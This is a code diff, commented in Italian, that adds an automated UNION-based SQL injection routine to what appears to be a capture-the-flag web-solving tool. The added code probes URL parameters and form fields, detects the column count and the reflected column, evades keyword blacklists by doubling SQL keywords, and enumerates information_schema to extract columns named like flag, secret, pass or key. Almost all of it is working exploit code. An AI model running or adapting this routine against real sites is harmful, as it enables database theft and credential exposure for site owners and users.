@@ -2183,6 +2183,116 @@ def attack_token_identity(start, inv, got):
     return got
 
 
+# keyword SQL tipicamente in blacklist (strip-once): le raddoppiamo cosi' che un
+# preg_replace non-ricorsivo le rimetta a posto. NON mettiamo AND/OR/ALL: sono
+# sottostringhe di identificatori comuni (informatiON, concAT) e li corromperebbero.
+_SQL_KW = ("UNION", "SELECT", "FROM", "WHERE", "INSERT", "DELETE", "UPDATE",
+           "LIMIT", "OFFSET", "FLAG")
+# firma di errore SQL: se c'e', il marker e' echeggiato nell'ERRORE (payload
+# strippato/rotto), non RIFLESSO da una UNION riuscita -> non e' un successo.
+_SQLERR = re.compile(r'(?i)(SQL syntax|SQLSTATE|PDOException|mysqli?_|Unknown column|'
+                     r"Warning:.*mysql|syntax to use near|ORA-\d|sqlite3\.|psycopg2|near \")")
+def _double_kw(s):
+    """UNION -> UNUNIONION (inserisce una copia a meta' parola): sopravvive a un
+    filtro che toglie la keyword UNA volta. Applicato anche ai nomi tabella/colonna
+    che contengono 'flag'."""
+    for kw in _SQL_KW:
+        h = len(kw) // 2
+        s = re.sub(kw, lambda m: m.group(0)[:h] + m.group(0) + m.group(0)[h:], s, flags=re.I)
+    return s
+
+
+def attack_sqli_union(start, inv, pages, got):
+    """UNION-based SQLi GENERALE con bypass blacklist (strip-once): trova n.colonne e
+    colonna riflessa con marker, enumera information_schema, estrae la colonna/tabella
+    'flag-like'. Prova payload normali E raddoppiati (WAF). Niente nome di challenge.
+    I campi del form vengono provati sull'action E sugli endpoint .php scoperti (il
+    form spesso non ha action o invia a un handler sibling, es. database.php)."""
+    grab = _grab(got)
+    budget = [160]
+    targets = [("param", bu, k, v) for (bu, k), v in list(inv["params"].items())]
+    # endpoint dinamici scoperti nel crawl (stesso host): candidati-handler per i campi
+    eps = []
+    for p in (pages or []):
+        pu = urllib.parse.urlsplit(p["url"])
+        if pu.netloc == urllib.parse.urlsplit(start).netloc and re.search(r'\.(php|aspx?|jsp|cgi|pl|py|rb)$', pu.path or ""):
+            eps.append(pu._replace(query="", fragment="").geturl())
+    eps = list(dict.fromkeys(eps))
+    for f in inv["forms"]:
+        acts = list(dict.fromkeys([f["action"]] + eps))    # action + handler scoperti
+        for n, ty, v in f["fields"]:
+            if ty in ("text", "email", "search", "", "password"):
+                for act in acts:
+                    ff = dict(f, action=act)
+                    targets.append(("form", ff, n, v))
+
+    def send(kind, a, k, payload):
+        if budget[0] <= 0:
+            return ""
+        budget[0] -= 1
+        if kind == "param":
+            _, _, bb, _ = http(a + "?" + urllib.parse.urlencode({k: payload}),
+                               note="sqli-union", timeout=8)
+            return bb or ""
+        data = {}
+        for nn, ty, vv in a["fields"]:
+            if ty in ("reset", "image", "file"):
+                continue
+            data[nn] = (vv or "1") if ty in ("submit", "button") else (
+                payload if nn == k else vv)
+        _, _, bb = _post_nr(a["action"], data, a.get("method", "POST"))
+        return bb or ""
+
+    for kind, a, k, v in targets:
+        found = None
+        for ctx in ("'", "", "\""):                  # stringa o numerico
+            for ncol in range(1, 6):
+                # marker COMPUTATI a*b: l'esecuzione reale riflette il PRODOTTO, l'echo
+                # dell'input riflette 'a*b' -> distingue UNION eseguita da semplice echo.
+                cols = [f"{9001 + i}*{10007 + i * 13}" for i in range(ncol)]
+                prods = [str((9001 + i) * (10007 + i * 13)) for i in range(ncol)]
+                # prefisso NON-matchante (zq7xk): la query base non torna righe, cosi'
+                # la riga della UNION affiora in fetch() (altrimenti esce una riga reale).
+                body = f"zq7xk{ctx} UNION SELECT {','.join(cols)}-- -"
+                for pay in dict.fromkeys([body, _double_kw(body)]):
+                    r = send(kind, a, k, pay)
+                    if _SQLERR.search(r):            # errore: payload rotto/strippato
+                        continue
+                    hit = next((i for i, p in enumerate(prods) if p in r), None)
+                    if hit is not None:              # il PRODOTTO c'e' -> UNION ESEGUITA davvero
+                        found = (ctx, ncol, hit, pay != body)
+                        break
+                if found or budget[0] <= 0:
+                    break
+            if found or budget[0] <= 0:
+                break
+        if not found:
+            continue
+        ctx, ncol, col, dbl = found
+
+        def inject(expr, tail=""):
+            cols = ["NULL"] * ncol
+            cols[col] = expr
+            body = f"zq7xk{ctx} UNION SELECT {','.join(cols)}{(' ' + tail) if tail else ''}-- -"
+            return _double_kw(body) if dbl else body
+
+        # enumera tabella:colonna del db corrente, poi estrai le colonne 'flag-like'
+        r = send(kind, a, k, inject("group_concat(table_name,0x3a,column_name)",
+                                    "FROM information_schema.columns WHERE table_schema=database()"))
+        pairs = re.findall(r'([A-Za-z0-9_]+):([A-Za-z0-9_]+)', r)
+        pairs.sort(key=lambda tc: 0 if re.search(r'(?i)flag|secret|pass|key', tc[0] + tc[1]) else 1)
+        for tbl, coln in list(dict.fromkeys(pairs))[:8]:
+            # inject() raddoppia l'intero payload quando dbl: i nomi con 'flag' si
+            # auto-raddoppiano. Qui passiamo i nomi REALI in chiaro.
+            r2 = send(kind, a, k, inject(coln, "FROM " + tbl))
+            grab(r2, f"sqli union {tbl}.{coln}")
+            if got:
+                return got
+        if budget[0] <= 0:
+            break
+    return got
+
+
 def _auto_solve(start, inv, pages, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     vprint("-- Attacchi automatici (per tecnica, su tutti gli input) --")
@@ -2203,6 +2313,8 @@ def _auto_solve(start, inv, pages, got):
                       lambda: attack_type_juggle(start, inv, got)),
                      ("SQL injection (login user+pass incluso)",
                       lambda: attack_sqli(start, inv, got)),
+                     ("SQLi UNION + bypass blacklist (enumera + estrae)",
+                      lambda: attack_sqli_union(start, inv, pages, got)),
                      ("login utente+password (anche registrazione)",
                       lambda: attack_login_flow(start, inv, got)),
                      ("valori forzati dal sorgente (opzioni/switch nascosti)",
